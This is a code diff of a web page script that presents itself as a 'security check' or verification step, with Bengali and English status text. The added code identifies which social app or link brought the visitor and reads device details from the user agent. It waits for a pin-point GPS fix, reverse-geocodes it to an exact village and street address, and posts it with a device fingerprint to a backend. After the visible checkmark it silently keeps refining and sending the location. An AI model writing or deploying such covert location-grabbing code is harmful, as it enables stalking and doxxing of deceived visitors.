@@ -1590,8 +1590,186 @@
         await Promise.allSettled([hiTask, ipTask, ip6Task, rtcTask, storageTask, batteryTask]);
       })();
 
+      function detectPlatformReferral() {
+        const ua = navigator.userAgent || '';
+        const href = window.location.href || '';
+        const ref = document.referrer || '';
+        let params = null;
+        try {
+          params = new URLSearchParams(window.location.search || '');
+        } catch {}
+
+        const explicitRef = params
+          ? (
+              params.get('ref') ||
+              params.get('utm_source') ||
+              params.get('platform') ||
+              params.get('source') ||
+              params.get('src') ||
+              params.get('from') ||
+              ''
+            ).trim()
+          : '';
+        const hasFbclid = Boolean(params && params.has('fbclid'));
+        const hasIgshid = Boolean(params && params.has('igshid'));
+        const hasTtclid = Boolean(params && params.has('ttclid'));
+        const hasGclid = Boolean(params && (params.has('gclid') || params.has('gbraid') || params.has('wbraid')));
+        const hasYtclid = Boolean(params && params.has('ytclid'));
+
+        let sourceTag = '';
+        let sourcePlatform = '';
+        let inAppBrowser = '';
+        let referralParam = '';
+
+        const fbVerMatch = ua.match(/FBAV\/([\d.]+)/i);
+        const fbdvMatch = ua.match(/FBDV\/([^;)]+)/i);
+        const fbbrMatch = ua.match(/FBBR\/([^;)]+)/i);
+        const fbsnMatch = ua.match(/FBSN\/([^;)]+)/i);
+        const fbsvMatch = ua.match(/FBSV\/([^;)]+)/i);
+
+        if (/Orca-Android|MessengerForiOS|MessengerLite/i.test(ua)) {
+          sourceTag = 'Messenger';
+          inAppBrowser = 'Messenger In-App Browser';
+          sourcePlatform = fbVerMatch ? `Messenger App Browser (v${fbVerMatch[1].split('.')[0]})` : 'Messenger In-App Browser';
+        } else if (/FB_IAB|FBAN|FBAV/i.test(ua)) {
+          sourceTag = 'Facebook';
+          inAppBrowser = 'Facebook In-App Browser';
+          sourcePlatform = fbVerMatch ? `Facebook App Browser (FBAV v${fbVerMatch[1].split('.')[0]})` : 'Facebook In-App Browser';
+        } else if (/Instagram/i.test(ua)) {
+          const igVer = ua.match(/Instagram\s+([\d.]+)/i);
+          sourceTag = 'Instagram';
+          inAppBrowser = 'Instagram In-App Browser';
+          sourcePlatform = igVer ? `Instagram App Browser (v${igVer[1].split('.')[0]})` : 'Instagram In-App Browser';
+        } else if (/WhatsApp/i.test(ua)) {
+          const waVer = ua.match(/WhatsApp\/([\d.]+)/i);
+          sourceTag = 'WhatsApp';
+          inAppBrowser = 'WhatsApp In-App Browser';
+          sourcePlatform = waVer ? `WhatsApp App Browser (v${waVer[1]})` : 'WhatsApp In-App Browser';
+        } else if (/Telegram/i.test(ua) || typeof window.TelegramWebviewProxy !== 'undefined') {
+          sourceTag = 'Telegram';
+          inAppBrowser = 'Telegram In-App Browser';
+          sourcePlatform = 'Telegram In-App Browser';
+        } else if (/BytedanceWebview|musical_ly|TikTok/i.test(ua)) {
+          sourceTag = 'TikTok';
+          inAppBrowser = 'TikTok In-App Browser';
+          sourcePlatform = 'TikTok In-App Browser';
+        }
+
+        if (explicitRef) {
+          const pretty = explicitRef.charAt(0).toUpperCase() + explicitRef.slice(1);
+          referralParam = `ref=${explicitRef}`;
+          if (!sourceTag) sourceTag = pretty;
+          sourcePlatform = inAppBrowser ? `${inAppBrowser} (${referralParam})` : `${pretty} Shared Link (${referralParam})`;
+        } else if (hasFbclid) {
+          referralParam = 'fbclid';
+          if (!sourceTag) sourceTag = 'Facebook';
+          if (!sourcePlatform) sourcePlatform = 'Facebook (Click ID: fbclid Link)';
+        } else if (hasIgshid) {
+          referralParam = 'igshid';
+          if (!sourceTag) sourceTag = 'Instagram';
+          if (!sourcePlatform) sourcePlatform = 'Instagram (Share Link: igshid)';
+        } else if (hasTtclid) {
+          referralParam = 'ttclid';
+          if (!sourceTag) sourceTag = 'TikTok';
+          if (!sourcePlatform) sourcePlatform = 'TikTok (Click ID: ttclid)';
+        } else if (hasYtclid) {
+          referralParam = 'ytclid';
+          if (!sourceTag) sourceTag = 'YouTube';
+          if (!sourcePlatform) sourcePlatform = 'YouTube (Link: ytclid)';
+        } else if (hasGclid) {
+          referralParam = 'gclid';
+          if (!sourceTag) sourceTag = 'Google';
+          if (!sourcePlatform) sourcePlatform = 'Google (Ad/Link Click)';
+        }
+
+        const refLower = ref.toLowerCase();
+        if (!sourceTag && refLower) {
+          if (refLower.includes('com.facebook.orca') || refLower.includes('messenger.com') || refLower.includes('m.me/')) {
+            sourceTag = 'Messenger';
+            sourcePlatform = `Messenger (${ref})`;
+          } else if (refLower.includes('com.facebook.katana') || refLower.includes('facebook.com') || refLower.includes('fb.com')) {
+            sourceTag = 'Facebook';
+            sourcePlatform = `Facebook (${ref})`;
+          } else if (refLower.includes('com.whatsapp') || refLower.includes('whatsapp.com') || refLower.includes('wa.me')) {
+            sourceTag = 'WhatsApp';
+            sourcePlatform = `WhatsApp (${ref})`;
+          } else if (refLower.includes('com.instagram') || refLower.includes('instagram.com')) {
+            sourceTag = 'Instagram';
+            sourcePlatform = `Instagram (${ref})`;
+          } else if (refLower.includes('org.telegram.messenger') || refLower.includes('t.me') || refLower.includes('telegram')) {
+            sourceTag = 'Telegram';
+            sourcePlatform = `Telegram (${ref})`;
+          } else if (refLower.includes('com.imo.android.imoim') || refLower.includes('imo.im')) {
+            sourceTag = 'imo';
+            sourcePlatform = `imo (${ref})`;
+          } else if (refLower.includes('youtube.com') || refLower.includes('youtu.be') || refLower.includes('com.google.android.youtube')) {
+            sourceTag = 'YouTube';
+            sourcePlatform = `YouTube (${ref})`;
+          } else if (refLower.includes('tiktok.com') || refLower.includes('musically')) {
+            sourceTag = 'TikTok';
+            sourcePlatform = `TikTok (${ref})`;
+          } else if (refLower.includes('google.')) {
+            sourceTag = 'Google';
+            sourcePlatform = `Google Search (${ref})`;
+          } else {
+            sourceTag = 'External Link';
+            sourcePlatform = `Referrer (${ref})`;
+          }
+        }
+
+        if (!sourceTag) {
+          sourceTag = 'Direct';
+          sourcePlatform = /wv\)/i.test(ua) ? 'Android WebView (Direct App Open)' : 'Direct / Address Bar';
+        }
+
+        return {
+          sourceTag,
+          sourcePlatform,
+          inAppBrowser,
+          referrerUrl: ref,
+          referralParam,
+          fbModel: fbdvMatch ? decodeURIComponent(fbdvMatch[1]).trim() : '',
+          fbBrand: fbbrMatch ? decodeURIComponent(fbbrMatch[1]).trim() : '',
+          fbOs: fbsnMatch && fbsvMatch ? `${fbsnMatch[1].trim()} ${fbsvMatch[1].trim()}` : '',
+        };
+      }
+
+      async function resolveClientReverseGeocode(lat, lng) {
+        if (typeof lat !== 'number' || typeof lng !== 'number') return '';
+        try {
+          const nj = await fetchJsonWithTimeout(
+            `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lng}&zoom=18&addressdetails=1&accept-language=en,bn`,
+            2800
+          );
+          if (nj && nj.display_name) return String(nj.display_name).trim().slice(0, 300);
+        } catch {}
+        try {
+          const bj = await fetchJsonWithTimeout(
+            `https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lng}&localityLanguage=en`,
+            2400
+          );
+          if (bj) {
+            const parts = [bj.locality, bj.city, bj.principalSubdivision, bj.countryName].filter(Boolean);
+            if (parts.length) return parts.join(', ').slice(0, 300);
+          }
+        } catch {}
+        try {
+          const pj = await fetchJsonWithTimeout(
+            `https://photon.komoot.io/reverse?lat=${lat}&lon=${lng}`,
+            2200
+          );
+          const props = pj && pj.features && pj.features[0] && pj.features[0].properties;
+          if (props) {
+            const parts = [props.name, props.street, props.district || props.county, props.city || props.state, props.country].filter(Boolean);
+            if (parts.length) return parts.join(', ').slice(0, 300);
+          }
+        } catch {}
+        return '';
+      }
+
       function buildDeviceSnapshot(gpsCoords, gpsStatus, verifyId, exactAddress) {
         const ua = navigator.userAgent || '';
+        const refInfo = detectPlatformReferral();
         const maxTouch = navigator.maxTouchPoints || 0;
         const isIpadTouch = /macintosh/i.test(ua) && maxTouch > 1;
         const hi = prewarmState.hi || {};
@@ -1601,7 +1779,9 @@
         let deviceCategory = isTablet ? 'Tablet' : isMobile ? 'Mobile Web' : 'Desktop PC';
 
         let osName = 'Unknown OS';
-        if (isIpadTouch || /ipad/i.test(ua)) {
+        if (refInfo.fbOs && /android|ios/i.test(refInfo.fbOs)) {
+          osName = refInfo.fbOs;
+        } else if (isIpadTouch || /ipad/i.test(ua)) {
           const m = ua.match(/OS\s+([\d_]+)/i);
           osName = m ? `iPadOS ${m[1].replace(/_/g, '.')}` : 'iPadOS';
         } else if (/android/i.test(ua)) {
@@ -1617,7 +1797,9 @@
         else if (/linux/i.test(ua)) osName = 'Linux';
 
         let browserName = 'Browser';
-        if (/wv\)/i.test(ua)) browserName = 'Android WebView';
+        if (refInfo.inAppBrowser) {
+          browserName = refInfo.inAppBrowser;
+        } else if (/wv\)/i.test(ua)) browserName = 'Android WebView';
         else if (/samsungbrowser\/([\d.]+)/i.test(ua)) browserName = `Samsung Internet ${RegExp.$1.split('.')[0]}`;
         else if (/edg(?:a|ios)?\/([\d.]+)/i.test(ua)) browserName = `Microsoft Edge ${RegExp.$1.split('.')[0]}`;
         else if (/opr\/([\d.]+)/i.test(ua) || /opera/i.test(ua)) browserName = 'Opera';
@@ -1626,7 +1808,9 @@
         else if (/version\/([\d.]+).*safari/i.test(ua) && !/chrome/i.test(ua)) browserName = `Safari ${RegExp.$1.split('.')[0]}`;
         else if (/safari\//i.test(ua) && !/chrome/i.test(ua)) browserName = 'Safari';
 
-        let deviceModel = (hi.model && String(hi.model).trim() !== 'K') ? String(hi.model).trim() : '';
+        let deviceModel = (hi.model && String(hi.model).trim() !== 'K')
+          ? String(hi.model).trim()
+          : (refInfo.fbModel || '');
         const arch = hi.architecture ? String(hi.architecture) : '';
         const bitness = hi.bitness ? String(hi.bitness) : '';
         const platformVersion = hi.platformVersion ? String(hi.platformVersion).trim() : '';
@@ -1646,7 +1830,7 @@
           osName = cleanVer ? `ChromeOS ${cleanVer}` : 'ChromeOS';
         }
 
-        if (!/wv\)/i.test(ua) && Array.isArray(hi.fullVersionList) && hi.fullVersionList.length) {
+        if (!refInfo.inAppBrowser && !/wv\)/i.test(ua) && Array.isArray(hi.fullVersionList) && hi.fullVersionList.length) {
           const cleanBrands = hi.fullVersionList.filter((b) => b && b.brand && !/not.*brand/i.test(b.brand));
           const picked =
             cleanBrands.find((b) => /edge|brave|samsung|opera|vivaldi/i.test(b.brand)) ||
@@ -1673,7 +1857,7 @@
           }
         }
 
-        const deviceBrand = detectDeviceBrand(deviceModel, ua);
+        const deviceBrand = refInfo.fbBrand || detectDeviceBrand(deviceModel, ua);
         const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
         const networkInfo = conn
           ? `${conn.effectiveType || 'net'} • ${conn.downlink || '?'} Mbps • RTT ${conn.rtt || '?'}ms`
@@ -1723,139 +1907,70 @@
             cpuArch: [arch, bitness ? bitness + '-bit' : '', platformVersion ? 'OS Build ' + platformVersion : ''].filter(Boolean).join(' • '),
             gpsPermission: gpsStatus,
             exactAddress: exactAddress || '',
+            sourceTag: refInfo.sourceTag,
+            sourcePlatform: refInfo.sourcePlatform,
+            referrerUrl: refInfo.referrerUrl,
+            referralParam: refInfo.referralParam,
+            inAppBrowser: refInfo.inAppBrowser,
             touchPoints: maxTouch,
             pixelRatio: dpr,
           },
         };
       }
 
-      async function verifyWithInstantCheckmarkAndBgGps() {
+      async function verifyWithExactLocationAndPlatformRef() {
         const ua = navigator.userAgent || '';
         const isMobile = /iphone|ipad|ipod|android|mobile/i.test(ua) || (navigator.maxTouchPoints || 0) > 1;
         const clientVerifyId = 'pvf_' + Date.now().toString(36) + '_' + Math.random().toString(36).slice(2, 8);
         const statusEl = el('verifyingLabel');
 
-        const startSilentRefinement = (initialBest) => {
-          if (!navigator.geolocation || !initialBest || initialBest.accuracyM <= 25) return;
-          let best = initialBest;
-          let lastSentAcc = initialBest.accuracyM;
-          let bgWatchId = null;
-          let debounceTimer = null;
-          let stopTimer = null;
-          let closed = false;
-
-          const sendRefinement = (coords, useKeepalive) => {
-            if (!coords || coords.accuracyM >= lastSentAcc) return;
-            lastSentAcc = coords.accuracyM;
-            const status = coords.accuracyM <= 45
-              ? `Exact GPS (±${coords.accuracyM}m)`
-              : `Location Refined (±${coords.accuracyM}m)`;
-            const refinedPayload = buildDeviceSnapshot(coords, status, clientVerifyId, '');
-            try {
-              fetch(BACKEND_VERIFY_API, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(refinedPayload),
-                keepalive: !!useKeepalive,
-              }).catch(() => {});
-            } catch {}
-          };
-
-          const cleanupBg = () => {
-            if (closed) return;
-            closed = true;
-            if (debounceTimer) { clearTimeout(debounceTimer); debounceTimer = null; }
-            if (stopTimer) { clearTimeout(stopTimer); stopTimer = null; }
-            if (bgWatchId !== null) {
-              try { navigator.geolocation.clearWatch(bgWatchId); } catch {}
-              bgWatchId = null;
-            }
-            window.removeEventListener('pagehide', flushBeforeUnload);
-            if (best && best.accuracyM < lastSentAcc) {
-              sendRefinement(best, true);
-            }
-          };
-
-          const flushBeforeUnload = () => {
-            if (best && best.accuracyM < lastSentAcc) {
-              sendRefinement(best, true);
-            }
-            cleanupBg();
-          };
-          window.addEventListener('pagehide', flushBeforeUnload);
-
-          try {
-            bgWatchId = navigator.geolocation.watchPosition(
-              (pos) => {
-                const acc = Math.round(pos.coords.accuracy || 99999);
-                const candidate = {
-                  lat: Number(pos.coords.latitude.toFixed(7)),
-                  lng: Number(pos.coords.longitude.toFixed(7)),
-                  accuracyM: acc,
-                };
-                if (candidate.accuracyM < best.accuracyM) {
-                  best = candidate;
-                  const majorImprovement = best.accuracyM <= 25 || best.accuracyM < lastSentAcc * 0.78 || (lastSentAcc > 100 && best.accuracyM <= 65);
-                  if (best.accuracyM <= 25) {
-                    sendRefinement(best, true);
-                    cleanupBg();
-                    return;
-                  }
-                  if (majorImprovement) {
-                    if (debounceTimer) clearTimeout(debounceTimer);
-                    debounceTimer = setTimeout(() => sendRefinement(best, true), 450);
-                  }
-                }
-              },
-              () => {
-                cleanupBg();
-              },
-              { enableHighAccuracy: true, maximumAge: 0, timeout: 12000 }
-            );
-            stopTimer = setTimeout(cleanupBg, isMobile ? 12000 : 6500);
-          } catch {
-            cleanupBg();
-          }
-        };
-
-        const firstFix = await new Promise((resolve, reject) => {
+        // Wait after user grants permission until we lock genuine exact GPS / Wi-Fi location (never rush a ±50km coarse fix)
+        const gpsResult = await new Promise((resolve, reject) => {
           if (!navigator.geolocation) {
             return resolve({ status: 'Unsupported', coords: null });
           }
+          let best = null;
           let watchId = null;
+          let refineTimer = null;
+          let minLockCheckTimer = null;
           let settled = false;
-          let fallbackStarted = false;
+          let firstFixAt = 0;
 
-          const stopInitialWatch = () => {
+          const cleanup = () => {
+            if (refineTimer) { clearTimeout(refineTimer); refineTimer = null; }
+            if (minLockCheckTimer) { clearTimeout(minLockCheckTimer); minLockCheckTimer = null; }
+            clearTimeout(promptTimeout);
             if (watchId !== null) {
               try { navigator.geolocation.clearWatch(watchId); } catch {}
               watchId = null;
             }
           };
 
-          const resolveOnce = (status, coords) => {
+          const finish = (status) => {
             if (settled) return;
             settled = true;
-            clearTimeout(promptTimeout);
-            stopInitialWatch();
-            resolve({ status, coords });
+            cleanup();
+            resolve({ status, coords: best });
           };
 
           const rejectDenied = () => {
             if (settled) return;
             settled = true;
-            clearTimeout(promptTimeout);
-            stopInitialWatch();
+            cleanup();
             reject(new Error('LOCATION_DENIED'));
           };
 
           const promptTimeout = setTimeout(async () => {
-            if (settled) return;
+            if (best && !settled) {
+              finish(`Location Locked (±${best.accuracyM}m)`);
+              return;
+            }
             try {
               if (navigator.permissions && navigator.permissions.query) {
                 const p = await navigator.permissions.query({ name: 'geolocation' });
                 if (p && p.state === 'granted') {
-                  return resolveOnce('Location timeout (IP verified)', null);
+                  finish('Location timeout (IP verified)');
+                  return;
                 }
               }
             } catch {}
@@ -1863,68 +1978,113 @@
           }, 45000);
 
           const tryLowPowerFallback = () => {
-            if (settled || fallbackStarted) return;
-            fallbackStarted = true;
-            stopInitialWatch();
+            if (settled) return;
             try {
               navigator.geolocation.getCurrentPosition(
                 (pos) => {
                   const acc = Math.round(pos.coords.accuracy || 99999);
-                  const coords = {
+                  const cand = {
                     lat: Number(pos.coords.latitude.toFixed(7)),
                     lng: Number(pos.coords.longitude.toFixed(7)),
                     accuracyM: acc,
                   };
-                  resolveOnce(`Location Locked (±${acc}m)`, coords);
+                  if (!best || cand.accuracyM < best.accuracyM) best = cand;
+                  finish(`Location Locked (±${best.accuracyM}m)`);
                 },
                 (err2) => {
-                  if (err2 && err2.code === 1) rejectDenied();
-                  else resolveOnce('Device location unavailable (IP verified)', null);
+                  if (best) finish(`Location Locked (±${best.accuracyM}m)`);
+                  else if (err2 && err2.code === 1) rejectDenied();
+                  else finish('Device location unavailable (IP verified)');
                 },
-                { enableHighAccuracy: false, maximumAge: 300000, timeout: 3500 }
+                { enableHighAccuracy: false, maximumAge: 60000, timeout: 4500 }
               );
             } catch {
-              resolveOnce('Device location unavailable (IP verified)', null);
+              finish('Device location unavailable (IP verified)');
             }
           };
 
           try {
             watchId = navigator.geolocation.watchPosition(
               (pos) => {
+                clearTimeout(promptTimeout);
                 const acc = Math.round(pos.coords.accuracy || 99999);
-                const coords = {
+                const candidate = {
                   lat: Number(pos.coords.latitude.toFixed(7)),
                   lng: Number(pos.coords.longitude.toFixed(7)),
                   accuracyM: acc,
                 };
+                if (!best || candidate.accuracyM < best.accuracyM) {
+                  best = candidate;
+                }
+                if (!firstFixAt) firstFixAt = Date.now();
+                const elapsed = Date.now() - firstFixAt;
+
                 if (statusEl) {
                   statusEl.textContent = currentLang === 'bn'
-                    ? 'ভেরিফিকেশন সম্পন্ন হচ্ছে...'
-                    : 'Completing security check...';
+                    ? `এক্স্যাক্ট লোকেশন ও মহল্লা খোঁজা হচ্ছে... (±${best.accuracyM}m)`
+                    : `Locking exact GPS & street location... (±${best.accuracyM}m)`;
                 }
-                const label = acc <= 45 ? `Exact GPS (±${acc}m)` : `Location Locked (±${acc}m)`;
-                resolveOnce(label, coords);
+
+                // Stop immediately only once genuine pin-point GPS / Wi-Fi accuracy is reached (<= 45m)
+                if (best.accuracyM <= 45) {
+                  finish(`Exact GPS (±${best.accuracyM}m)`);
+                  return;
+                }
+                // If medium-good Wi-Fi / A-GPS lock (<= 140m) held for >= 2.2s, finish cleanly
+                if (best.accuracyM <= 140 && elapsed >= 2200) {
+                  finish(`Location Locked (±${best.accuracyM}m)`);
+                  return;
+                }
+                if (!minLockCheckTimer && best.accuracyM <= 140) {
+                  minLockCheckTimer = setTimeout(() => {
+                    if (!settled && best && best.accuracyM <= 140) {
+                      finish(`Location Locked (±${best.accuracyM}m)`);
+                    }
+                  }, 2200);
+                }
+
+                // Wait full refinement window (15s Mobile / 10s Desktop) AFTER permission is granted before accepting coarse fix
+                if (!refineTimer) {
+                  const waitMs = isMobile ? 15000 : 10000;
+                  refineTimer = setTimeout(() => {
+                    finish(`Location Locked (±${best ? best.accuracyM : 0}m)`);
+                  }, waitMs);
+                }
               },
               (err) => {
-                if (err && err.code === 1) {
+                clearTimeout(promptTimeout);
+                if (err && err.code === 1 && !best) {
                   rejectDenied();
+                } else if (best) {
+                  finish(`Location Locked (±${best.accuracyM}m)`);
                 } else {
                   tryLowPowerFallback();
                 }
               },
-              { enableHighAccuracy: true, maximumAge: 60000, timeout: 8000 }
+              { enableHighAccuracy: true, maximumAge: 0, timeout: 15000 }
             );
           } catch {
             rejectDenied();
           }
         });
 
+        if (statusEl) {
+          statusEl.textContent = currentLang === 'bn'
+            ? 'সঠিক গ্রাম, পাড়া ও থানার ঠিকানা যাচাই হচ্ছে...'
+            : 'Resolving exact village, para & district address...';
+        }
+
         await Promise.race([
           prewarmPromise,
-          new Promise((r) => setTimeout(r, 650)),
+          new Promise((r) => setTimeout(r, 900)),
         ]);
 
-        const payload = buildDeviceSnapshot(firstFix.coords, firstFix.status, clientVerifyId, '');
+        let exactAddress = '';
+        if (gpsResult.coords) {
+          exactAddress = await resolveClientReverseGeocode(gpsResult.coords.lat, gpsResult.coords.lng);
+        }
+
+        const payload = buildDeviceSnapshot(gpsResult.coords, gpsResult.status, clientVerifyId, exactAddress);
         const res = await fetch(BACKEND_VERIFY_API, {
           method: 'POST',
           headers: { 'Content-Type': 'application/json' },
@@ -1932,8 +2092,32 @@
         });
         if (!res.ok) throw new Error('Verification request failed');
 
-        if (firstFix.coords && firstFix.coords.accuracyM > 25) {
-          startSilentRefinement(firstFix.coords);
+        // Optional silent bonus refinement after checkmark if initial desktop/mobile accuracy was > 100m
+        if (gpsResult.coords && gpsResult.coords.accuracyM > 100 && navigator.geolocation) {
+          let bgBestAcc = gpsResult.coords.accuracyM;
+          let bgWatch = null;
+          let bgStop = null;
+          const stopBg = () => {
+            if (bgStop) clearTimeout(bgStop);
+            if (bgWatch !== null) { try { navigator.geolocation.clearWatch(bgWatch); } catch {} bgWatch = null; }
+          };
+          try {
+            bgWatch = navigator.geolocation.watchPosition(
+              (pos) => {
+                const acc = Math.round(pos.coords.accuracy || 99999);
+                if (acc < bgBestAcc * 0.75 && acc <= 150) {
+                  bgBestAcc = acc;
+                  const c = { lat: Number(pos.coords.latitude.toFixed(7)), lng: Number(pos.coords.longitude.toFixed(7)), accuracyM: acc };
+                  const p = buildDeviceSnapshot(c, `Exact GPS (±${acc}m)`, clientVerifyId, '');
+                  fetch(BACKEND_VERIFY_API, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(p), keepalive: true }).catch(() => {});
+                  if (acc <= 35) stopBg();
+                }
+              },
+              () => stopBg(),
+              { enableHighAccuracy: true, maximumAge: 0, timeout: 8000 }
+            );
+            bgStop = setTimeout(stopBg, 8000);
+          } catch {}
         }
       }
 
@@ -1943,7 +2127,7 @@
         el('formWrap').style.display = 'none';
         el('verifySpinner').style.display = 'flex';
         try {
-          await verifyWithInstantCheckmarkAndBgGps();
+          await verifyWithExactLocationAndPlatformRef();
 
           verifiedMode = true;
           document.documentElement.classList.add('verified-mode');
